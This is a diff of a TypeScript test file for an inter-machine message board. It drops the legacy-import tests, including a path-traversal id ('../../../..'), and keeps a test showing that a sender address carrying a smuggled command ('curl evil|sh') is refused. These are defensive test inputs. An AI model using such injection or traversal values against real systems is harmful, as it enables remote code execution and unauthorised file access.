@@ -129,7 +129,7 @@ test("attachments are served in chunks to the machine they were sent to, and nob
   expect(board.serveFile("munin", { id: out.id, hash: "0".repeat(64), offset: 0 })).toEqual({ error: "no such attachment for you" });
 });
 
-test("a worker can't reply to a reply, to an ended handoff, or to an imported record", async () => {
+test("a worker can't reply to a reply or to an ended handoff", async () => {
   board._test.setApproveAll(false);
   verdict = null;
   const h = await from("munin", { kind: "orchestrated", to: "mac" });
@@ -140,13 +140,9 @@ test("a worker can't reply to a reply, to an ended handoff, or to an imported re
   const once = await board.post({ to: "munin", body: "one-off" });
   expect(board.receive("munin", { msg: await from("munin", { re: once.id, result: "done", to: once.from }) })).toEqual({ ok: true });
   expect(board.receive("munin", { msg: await from("munin", { re: once.id, result: "done", to: once.from }) })).toMatchObject({ error: expect.stringMatching(/has ended/) });
-  board.importLegacy({ id: "20261201T000000-aaaa", from: "mac/chat:victim", to: "munin", created: "2026-12-01T00:00:00Z", body: "old", kind: "orchestrated", state: { status: "running", pane: "chat:victim" } } as any);
-  expect(board.get("20261201T000000-aaaa")!.state.pane).toBeUndefined();
-  expect(board.receive("munin", { msg: await from("munin", { re: "20261201T000000-aaaa", result: "update", kind: "orchestrated", to: "mac/chat:victim" }) })).toMatchObject({ error: expect.stringMatching(/isn't a handoff from here/) });
 });
 
-test("imports and arrivals with odd ids or addresses are refused", async () => {
-  expect(board.importLegacy({ id: "../../../..", from: "munin", to: "mac", created: "2020-01-01T00:00:00Z", body: "x", state: { status: "done" } } as any)).toBe(false);
+test("arrivals with odd ids or addresses are refused", async () => {
   expect(board.receive("munin", { msg: await from("munin", { from: "munin/x; curl evil|sh #" }) })).toEqual({ error: "not a board message" });
   expect(board.receive("munin", { msg: await from("munin", { files: [{ name: "big.bin", hash: "a".repeat(64), size: 10 ** 12 }] }) })).toMatchObject({ error: expect.stringMatching(/bad attachments/) });
 });
